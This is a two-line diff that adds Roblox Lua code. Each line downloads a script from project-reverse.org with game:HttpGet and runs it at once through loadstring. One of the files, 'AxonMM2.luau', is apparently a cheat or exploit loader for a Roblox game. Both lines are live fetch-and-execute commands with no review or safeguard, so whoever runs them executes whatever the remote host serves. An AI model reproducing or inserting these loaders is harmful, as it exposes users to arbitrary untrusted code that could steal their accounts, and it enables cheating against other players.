@@ -1,0 +1,2 @@
+loadstring(game:HttpGet("https://project-reverse.org/api/run/5500e64348b549ab8c75e86358f18cdd"))()
+loadstring(game:HttpGet("https://cdn.project-reverse.org/AxonMM2.luau"))()
